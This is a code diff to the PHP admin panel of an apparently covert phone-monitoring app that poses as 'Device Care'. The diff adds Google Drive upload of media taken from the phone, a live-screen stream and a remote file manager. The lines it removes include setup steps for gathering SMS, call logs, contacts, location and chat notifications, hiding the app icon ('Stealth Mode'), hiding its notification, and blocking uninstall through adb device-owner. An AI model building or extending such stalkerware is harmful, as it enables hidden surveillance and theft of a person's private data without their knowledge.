@@ -46,6 +46,22 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         } elseif ($action === 'clear_firebase_sa') {
             tracker_clear_firebase_sa($conn);
             $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'Firebase service account key removed.'];
+        } elseif ($action === 'save_drive_config') {
+            $res = tracker_save_drive_config($conn, [
+                'enabled'     => ! empty($_POST['drive_enabled']),
+                'folder_id'   => (string) ($_POST['drive_folder_id'] ?? ''),
+                'folder_name' => (string) ($_POST['drive_folder_name'] ?? ''),
+                'account'     => (string) ($_POST['drive_account'] ?? ''),
+            ]);
+            $_SESSION['tracker_flash'] = ['type' => $res['ok'] ? 'success' : 'error', 'msg' => $res['message']];
+        } elseif ($action === 'test_drive') {
+            $res = tracker_drive_test($conn);
+            $_SESSION['tracker_flash'] = ['type' => $res['ok'] ? 'success' : 'error', 'msg' => $res['message']];
+        } elseif ($action === 'disconnect_drive') {
+            tracker_save_setting($conn, 'tracker_drive_config', json_encode([
+                'enabled' => false, 'folder_id' => '', 'folder_name' => '', 'account' => '', 'updated_at' => date('Y-m-d H:i:s'),
+            ]));
+            $_SESSION['tracker_flash'] = ['type' => 'success', 'msg' => 'Google Drive disconnected.'];
         } elseif ($action === 'add_demo_device') {
             $demoUid = 'demo-pixel-8-pro';
             $stmt = $conn->prepare('SELECT id FROM tracker_devices WHERE device_uid = ? LIMIT 1');
@@ -379,6 +395,8 @@ $apkSize   = $apkExists ? filesize($apkPath) : 0;
 $apkMtime  = $apkExists ? date('d M Y, h:i A', (int) filemtime($apkPath)) : '';
 $fbCfg     = tracker_get_firebase_config($conn);
 $fbReady   = ! empty($fbCfg['enabled']) && ! empty($fbCfg['has_service_account']);
+$drvCfg    = tracker_get_drive_config($conn);
+$drvReady  = ! empty($drvCfg['enabled']) && ! empty($drvCfg['has_key']) && $drvCfg['folder_id'] !== '';
 
 $device = null;
 if ($deviceId > 0) {
@@ -1073,10 +1091,11 @@ require_once dirname(__DIR__) . '/includes/header.php';
     .st-card-title i { color: #22d3ee; }
     .st-rtc-stage {
         position: relative; background: #05080d;
-        border: 1px solid #1e2736; border-radius: 6px; overflow: hidden;
+        border: 1px solid #1e2736; border-radius: 6px; overflow: visible;
         min-height: 240px; display: flex; align-items: center; justify-content: center;
     }
-    .st-rtc-stage video { width: 100%; height: 100%; max-height: 460px; object-fit: cover; display: block; background: #05080d; }
+    .st-rtc-stage video { width: 100%; height: 100%; max-height: 460px; object-fit: cover; display: block; background: #05080d; border-radius: 6px; }
+    .st-rtc-stage video.is-screen { object-fit: contain; }
     .st-rtc-top-tag {
         position: absolute; top: 10px; left: 10px; z-index: 5;
         display: inline-flex; align-items: center; gap: 6px;
@@ -1256,7 +1275,10 @@ require_once dirname(__DIR__) . '/includes/header.php';
     .trk-snap-tab .cnt { font-size: 0.65rem; font-family: var(--st-mono); opacity: 0.85; }
     .trk-chat-line { background: var(--st-bg); border: 1px solid var(--st-border); border-radius: 3px; padding: 6px 9px; font-size: 0.76rem; color: #dbe6f2; white-space: pre-wrap; word-break: break-word; }
     .trk-map-wrap { position: relative; height: 350px; border-radius: 4px; overflow: hidden; border: 1px solid var(--st-border); background: #05080d; }
-    #trackerMap { width: 100%; height: 100%; z-index: 1; }
+    #trackerMap { width: 100%; height: 100%; z-index: 1; background: #0a0e14; }
+    #trackerMap .leaflet-tile-pane {
+        filter: invert(100%) hue-rotate(180deg) brightness(92%) contrast(92%) saturate(72%);
+    }
     .trk-map-empty { position: absolute; inset: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 8px; color: var(--st-muted); font-size: 0.8rem; z-index: 2; background: rgba(10,14,20,0.92); text-align: center; padding: 1rem; }
     .trk-map-empty i { font-size: 1.8rem; color: var(--st-border-strong); }
     .trk-media-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(158px, 1fr)); gap: 0.65rem; }
@@ -1332,6 +1354,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 <button type="submit" class="trk-btn" title="Add or restore a demo mobile device"><i class="fas fa-flask" style="color:#22d3ee;"></i> Add Demo Device</button>
             </form>
             <button type="button" class="trk-btn" id="trkOpenFbBtn" data-open-fb-modal><i class="fas fa-fire" style="color:<?php echo $fbReady ? '#10b981' : '#f59e0b'; ?>;"></i> Firebase<?php echo $fbReady ? ' ✓' : ''; ?></button>
+            <button type="button" class="trk-btn" id="trkOpenDriveBtn" data-open-drive-modal><i class="fas fa-hard-drive" style="color:<?php echo $drvReady ? '#10b981' : '#f59e0b'; ?>;"></i> Google Drive<?php echo $drvReady ? ' ✓' : ''; ?></button>
             <button type="button" class="trk-btn" id="trkRefreshList"><i class="fas fa-rotate"></i> Refresh</button>
             <?php if ($apkExists): ?>
                 <a href="<?php echo htmlspecialchars($apkUrl); ?>" class="trk-btn primary" download><i class="fas fa-download"></i> Download APK</a>
@@ -1386,7 +1409,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                             <div class="trk-empty">
                                 <i class="fas fa-mobile-screen-button"></i>
                                 <strong style="color:#fff; display:block; margin-bottom:4px;">No devices connected yet</strong>
-                                Install the Mobile Tracker APK on your phone and open <strong>Device Care</strong> from the app drawer (or dial <code class="trk-code">*#*#4726#*#*</code>). It will auto-connect using the enrollment key below.
+                                Install the Mobile Tracker APK on your phone and open <strong>Device Care</strong> from the app drawer (or dial <code class="trk-code">*#*#4726#*#*</code>). It will auto-connect automatically.
                             </div>
                         </td>
                     </tr>
@@ -1433,61 +1456,6 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 <?php endif; ?>
                 </tbody>
             </table>
-        </div>
-    </div>
-
-    <div class="trk-grid-2">
-        <div class="trk-card">
-            <h3><i class="fas fa-key"></i> Auto-Connect Enrollment Key</h3>
-            <p class="trk-muted" style="font-size:0.84rem; margin:0 0 0.85rem 0;">The APK auto-registers using this key — no manual pairing code needed. Keep it in sync with the APK build.</p>
-            <div class="trk-key-box">
-                <div class="trk-key" id="trkEnrollKey"><?php echo htmlspecialchars($enrollKey); ?></div>
-                <button type="button" class="trk-btn sm" id="trkCopyKey"><i class="fas fa-copy"></i> Copy</button>
-            </div>
-            <form method="POST" style="margin-top:0.9rem; display:flex; gap:8px; flex-wrap:wrap; align-items:flex-end;">
-                <input type="hidden" name="action" value="save_enroll_key">
-                <div style="flex:1; min-width:180px;">
-                    <label class="trk-label">Set Custom Key</label>
-                    <input type="text" name="enroll_key" class="trk-input" value="<?php echo htmlspecialchars($enrollKey); ?>" pattern="[A-Za-z0-9\-_]{8,64}" required>
-                </div>
-                <button type="submit" class="trk-btn"><i class="fas fa-floppy-disk"></i> Save</button>
-            </form>
-            <form method="POST" style="margin-top:0.75rem;" onsubmit="return confirm('Generate a new enrollment key? The current APK will stop auto-registering until rebuilt with the new key.');">
-                <input type="hidden" name="action" value="regenerate_key">
-                <button type="submit" class="trk-btn sm"><i class="fas fa-arrows-rotate"></i> Regenerate Key</button>
-            </form>
-        </div>
-
-        <div class="trk-card">
-            <h3><i class="fas fa-mobile-screen-button"></i> APK &amp; Setup Guide</h3>
-            <?php if ($apkExists): ?>
-                <div style="display:flex; align-items:center; justify-content:space-between; gap:10px; flex-wrap:wrap; background:var(--bg-input); border:1px solid var(--border-color); border-radius:10px; padding:0.8rem 0.95rem; margin-bottom:0.9rem;">
-                    <div>
-                        <div style="font-weight:700; color:#fff; font-size:0.88rem;"><i class="fas fa-file-arrow-down" style="color:var(--primary-light);"></i> mobile-tracker.apk</div>
-                        <div class="trk-sub"><?php echo number_format($apkSize / 1048576, 2); ?> MB · Updated <?php echo htmlspecialchars($apkMtime); ?></div>
-                    </div>
-                    <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
-                        <a href="<?php echo htmlspecialchars($apkUrl); ?>" class="trk-btn primary sm" download><i class="fas fa-download"></i> Download</a>
-                        <button type="button" class="trk-btn sm" data-copy-apk-link data-apk-url="<?php echo htmlspecialchars($apkUrl); ?>"><i class="fas fa-link"></i> Copy Link</button>
-                    </div>
-                </div>
-            <?php else: ?>
-                <div class="trk-alert" style="margin-bottom:0.9rem; background:var(--bg-input); border:1px solid var(--border-color); color:var(--text-secondary);"><i class="fas fa-circle-info"></i> No APK uploaded yet. Build it locally and upload <code class="trk-code">public/downloads/mobile-tracker.apk</code>.</div>
-            <?php endif; ?>
-
-            <p class="trk-muted" style="font-size:0.8rem; margin:0 0 0.9rem 0;">APK builds run on your local PC, not on this server. Run <code class="trk-code">build-apk.ps1</code> (or <code class="trk-code">build-apk.bat</code>) in the project root, then upload the generated <code class="trk-code">public/downloads/mobile-tracker.apk</code> to the server.</p>
-
-            <ol class="trk-guide">
-                <li>Install the APK on your Android phone (allow "Install unknown apps").</li>
-                <li>Open <strong>Device Care</strong> from the app drawer (or dial <code class="trk-code">*#*#4726#*#*</code>). Permissions are requested automatically on first open.</li>
-                <li>Tap <strong>Grant All Permissions</strong> (allow Location "all the time", SMS, Call Log, Contacts, Calendar, Photos) and <strong>Enable Device Admin</strong>.</li>
-                <li>For Live Screen, remote control, chat screen &amp; browser capture, tap <strong>Enable Accessibility (Live Control)</strong> and <strong>Usage Access (App Activity)</strong> in the app. If Android shows <strong>Restricted setting</strong>, tap <strong>Fix Restricted Setting (Allow Accessibility)</strong> in the app → ⋮ → <strong>Allow restricted settings</strong>, then enable Accessibility again (or run <code class="trk-code">adb shell appops set com.devicecare.app ACCESS_RESTRICTED_SETTINGS allow</code>).</li>
-                <li>For WhatsApp / Messenger / other chat notifications, tap <strong>Enable Notification Access (Chats)</strong> in the app.</li>
-                <li>To hide the service notification, tap <strong>Hide Service Notification (Settings)</strong> in the app and turn the Device Care channel off.</li>
-                <li>Tap <strong>Hide Launcher Icon (Stealth Mode)</strong> to remove the icon. Reopen later by dialing <code class="trk-code">*#*#4726#*#*</code>.</li>
-                <li>For uninstall protection, connect USB with ADB and run:<br><code class="trk-code">adb shell dpm set-device-owner com.devicecare.app/.TrackerAdminReceiver</code></li>
-                <li>The phone auto-registers and appears in the list above within seconds. Live screen streams automatically while the Manage page is open, and notifications, chat screen text and browser activity are captured live. Phone data (messages, MMS, call logs, contacts, calendar, apps, files, gallery) is fetched only when you tap a Sync option in Live Controls.</li>
-            </ol>
         </div>
     </div>
 
@@ -1702,6 +1670,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                     </div>
                 </details>
                 <button type="button" class="trk-btn sm" data-open-fb-modal title="Firebase Settings"><i class="fas fa-fire" style="color:<?php echo $fbReady ? '#10b981' : '#f59e0b'; ?>;"></i></button>
+                <button type="button" class="trk-btn sm" data-open-drive-modal title="Google Drive Settings"><i class="fas fa-hard-drive" style="color:<?php echo $drvReady ? '#10b981' : '#f59e0b'; ?>;"></i></button>
                 <button type="button" class="trk-btn sm" id="trkRefreshDevice" title="Refresh Device"><i class="fas fa-rotate"></i></button>
                 <span class="trk-clock" id="studioClock">--:--:--</span>
             </div>
@@ -2150,6 +2119,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                     <select id="rtcSourceSel" class="st-rtc-sel">
                         <option value="camera_front" selected>Front Cam</option>
                         <option value="camera_back">Back Cam</option>
+                        <option value="screen">Live Screen</option>
                         <option value="audio">Audio Only</option>
                     </select>
                     <div class="st-rtc-eq" aria-hidden="true"><span></span><span></span><span></span><span></span><span></span><span></span></div>
@@ -2901,10 +2871,9 @@ require_once dirname(__DIR__) . '/includes/header.php';
     function initMap() {
         if (typeof L === 'undefined') return;
         map = L.map('trackerMap', { zoomControl: true, attributionControl: true }).setView([23.8103, 90.4125], 6);
-        L.tileLayer('https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png', {
+        L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
             maxZoom: 19,
-            subdomains: 'abcd',
-            attribution: '&copy; OpenStreetMap &copy; CARTO'
+            attribution: '&copy; OpenStreetMap contributors'
         }).addTo(map);
         map.on('click', function (e) {
             var latEl = document.getElementById('geoLatInput');
@@ -3044,8 +3013,11 @@ require_once dirname(__DIR__) . '/includes/header.php';
     }
 
     // ---- Full Remote File Manager ----
-    var fmState = { path: '/storage/emulated/0', root: '/storage/emulated/0', parent: '', lastListAt: '', lastFileAt: '', awaitingFile: false };
+    var fmState = { path: '/storage/emulated/0', root: '/storage/emulated/0', parent: '', lastListAt: '', lastFileAt: '', awaitingFile: false, awaitingList: false };
     function fmSend(cmd, params, cb) {
+        if (cmd === 'fs_list' || cmd === 'fs_mkdir' || cmd === 'fs_rename' || cmd === 'fs_delete' || cmd === 'fs_write') {
+            fmState.awaitingList = true;
+        }
         fetch(ADMIN_URL + '/tracker/command', {
             method: 'POST',
             credentials: 'same-origin',
@@ -3056,7 +3028,8 @@ require_once dirname(__DIR__) . '/includes/header.php';
             .then(function (res) {
                 toast(res && res.message ? res.message : 'Command queued.', !!(res && res.success));
                 if (typeof cb === 'function') cb(res);
-                setTimeout(refreshDevice, 800);
+                setTimeout(function () { refreshDevice(true); }, 1200);
+                setTimeout(function () { refreshDevice(true); }, 3200);
             })
             .catch(function () { toast('Failed to send file manager command.', false); });
     }
@@ -3073,6 +3046,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
         var listSnap = snaps && snaps.fs_list && snaps.fs_list.data ? snaps.fs_list : null;
         if (listSnap && listSnap.updated_at !== fmState.lastListAt) {
             fmState.lastListAt = listSnap.updated_at || '';
+            fmState.awaitingList = false;
             var d = listSnap.data || {};
             if (d.path) {
                 fmState.path = d.path;
@@ -3307,6 +3281,7 @@ require_once dirname(__DIR__) . '/includes/header.php';
                 return;
             }
             var selectedSource = srcSel ? srcSel.value : 'camera_front';
+            videoEl.classList.toggle('is-screen', selectedSource === 'screen');
             cleanup(false);
             active = true;
             lastSigId = 0;
@@ -4068,8 +4043,8 @@ require_once dirname(__DIR__) . '/includes/header.php';
         .then(function (res) {
             if (res.j && res.j.success) {
                 toast(res.j.message || (label + ' sent.'), true);
-                setTimeout(refreshDevice, 350);
-                setTimeout(refreshDevice, 1200);
+                setTimeout(function () { refreshDevice(false); }, 400);
+                setTimeout(function () { refreshDevice(true); }, 2200);
             } else {
                 toast((res.j && res.j.message) || 'Command failed.', false);
             }
@@ -4294,7 +4269,10 @@ require_once dirname(__DIR__) . '/includes/header.php';
     refreshDevice(true);
     sendWatch(false);
     setInterval(function () {
-        if (!document.hidden) refreshDevice(false);
+        if (!document.hidden) {
+            var needFull = (typeof fmState !== 'undefined' && (fmState.awaitingList || fmState.awaitingFile));
+            refreshDevice(needFull);
+        }
     }, 8000);
 })();
 </script>
@@ -4403,6 +4381,85 @@ require_once dirname(__DIR__) . '/includes/header.php';
     document.querySelectorAll('[data-close-fb-modal]').forEach(function (btn) { btn.addEventListener('click', closeFb); });
     modal.addEventListener('click', function (ev) { if (ev.target === modal) closeFb(); });
     document.addEventListener('keydown', function (ev) { if (ev.key === 'Escape' && modal.classList.contains('open')) closeFb(); });
+})();
+</script>
+
+<div class="trk-modal-backdrop" id="trkDriveModal" aria-hidden="true">
+    <div class="trk-modal-box" role="dialog" aria-modal="true" aria-labelledby="trkDriveModalTitle">
+        <div class="trk-modal-head">
+            <h3 id="trkDriveModalTitle"><i class="fas fa-hard-drive" style="color:#22d3ee;"></i> Google Drive Settings (Direct Upload)</h3>
+            <button type="button" class="trk-btn sm" data-close-drive-modal title="Close"><i class="fas fa-xmark"></i></button>
+        </div>
+        <form method="POST">
+            <input type="hidden" name="action" value="save_drive_config">
+            <input type="hidden" name="csrf_test_name" value="<?php echo htmlspecialchars(function_exists('csrf_hash') ? csrf_hash() : ($_COOKIE['csrf_cookie_name'] ?? '')); ?>">
+            <div class="trk-modal-body">
+                <div style="display:flex; align-items:center; justify-content:space-between; gap:0.5rem; flex-wrap:wrap;">
+                    <span class="trk-badge <?php echo $drvReady ? 'online' : 'pending'; ?>">
+                        <span class="trk-dot"></span><?php echo $drvReady ? 'Connected • Direct Upload ON' : (! empty($drvCfg['folder_id']) ? 'Folder Saved • Disabled' : 'Not Connected'); ?>
+                    </span>
+                    <?php if (! empty($drvCfg['account'])): ?>
+                        <span class="trk-sub" style="font-family:monospace; font-size:0.68rem;"><?php echo htmlspecialchars($drvCfg['account']); ?></span>
+                    <?php endif; ?>
+                </div>
+
+                <label style="display:inline-flex; align-items:center; gap:8px; font-size:0.82rem; font-weight:600; color:#f1f5f9; cursor:pointer;">
+                    <input type="checkbox" name="drive_enabled" value="1" <?php echo ! empty($drvCfg['enabled']) ? 'checked' : ''; ?>>
+                    Upload tracker media straight from the phone to Google Drive
+                </label>
+
+                <div style="display:grid; grid-template-columns:1fr 1fr; gap:0.7rem;">
+                    <div>
+                        <label class="trk-label">Google Account (for reference)</label>
+                        <input type="text" name="drive_account" class="trk-input" value="<?php echo htmlspecialchars($drvCfg['account'] ?? ''); ?>" placeholder="nurlabagency@gmail.com">
+                    </div>
+                    <div>
+                        <label class="trk-label">Folder Name (label only)</label>
+                        <input type="text" name="drive_folder_name" class="trk-input" value="<?php echo htmlspecialchars($drvCfg['folder_name'] ?? ''); ?>" placeholder="Device Care Media">
+                    </div>
+                </div>
+
+                <div>
+                    <label class="trk-label">Destination Folder — paste the Drive folder link or folder ID</label>
+                    <input type="text" name="drive_folder_id" class="trk-input" value="<?php echo htmlspecialchars($drvCfg['folder_id'] ?? ''); ?>" placeholder="https://drive.google.com/drive/folders/1AbCdEfGhIjKlMnOpQrStUvWxYz" style="font-family:monospace; font-size:0.75rem;">
+                    <div class="trk-sub" style="margin-top:0.3rem; font-size:0.7rem;">Example: https://drive.google.com/drive/folders/&lt;FOLDER_ID&gt; — the ID is the part after <code class="trk-code">/folders/</code>.</div>
+                </div>
+
+                <div class="trk-modal-note">
+                    <strong style="color:#fff;">Data flow — where files come from and where they go:</strong><br>
+                    <strong style="color:#22d3ee;">1. Phone</strong> → camera photo / screenshot / recorded audio / gallery item is queued by the tracker app.<br>
+                    <strong style="color:#22d3ee;">2. Phone → Google Drive (direct)</strong> → the app asks the server for a short-lived upload token, then sends the file straight to Drive folder <code class="trk-code"><?php echo htmlspecialchars($drvCfg['folder_id'] !== '' ? $drvCfg['folder_id'] : '<FOLDER_ID>'); ?></code>. No Google sign-in on the phone.<br>
+                    <strong style="color:#22d3ee;">3. Server</strong> → receives only the Drive file ID + metadata (no big file passes through the hosting server).<br>
+                    <strong style="color:#22d3ee;">4. Admin panel</strong> → lists and previews the Drive files through the Drive API using the Firebase service account.<br>
+                    <br>
+                    <strong style="color:#fff;">Access needed:</strong> the service account <code class="trk-code"><?php echo htmlspecialchars($drvCfg['client_email'] !== '' ? $drvCfg['client_email'] : 'firebase-adminsdk-…@&lt;project&gt;.iam.gserviceaccount.com'); ?></code> must be shared on that folder as <strong>Editor</strong>, and the <strong>Google Drive API</strong> must be enabled in the same Google Cloud project.
+                </div>
+            </div>
+            <div class="trk-modal-foot">
+                <div>
+                    <button type="submit" name="action" value="test_drive" class="trk-btn sm"><i class="fas fa-plug-circle-check"></i> Test Connection</button>
+                    <?php if (! empty($drvCfg['folder_id'])): ?>
+                        <button type="submit" name="action" value="disconnect_drive" class="trk-btn danger sm" onclick="return confirm('Disconnect Google Drive?');"><i class="fas fa-link-slash"></i> Disconnect</button>
+                    <?php endif; ?>
+                </div>
+                <div style="display:flex; gap:0.5rem;">
+                    <button type="button" class="trk-btn sm" data-close-drive-modal>Cancel</button>
+                    <button type="submit" class="trk-btn primary sm"><i class="fas fa-floppy-disk"></i> Save Drive Config</button>
+                </div>
+            </div>
+        </form>
+    </div>
+</div>
+<script>
+(function initDriveModal() {
+    var modal = document.getElementById('trkDriveModal');
+    if (!modal) return;
+    function openDrv() { modal.classList.add('open'); modal.setAttribute('aria-hidden', 'false'); }
+    function closeDrv() { modal.classList.remove('open'); modal.setAttribute('aria-hidden', 'true'); }
+    document.querySelectorAll('[data-open-drive-modal]').forEach(function (btn) { btn.addEventListener('click', openDrv); });
+    document.querySelectorAll('[data-close-drive-modal]').forEach(function (btn) { btn.addEventListener('click', closeDrv); });
+    modal.addEventListener('click', function (ev) { if (ev.target === modal) closeDrv(); });
+    document.addEventListener('keydown', function (ev) { if (ev.key === 'Escape' && modal.classList.contains('open')) closeDrv(); });
 })();
 </script>
 
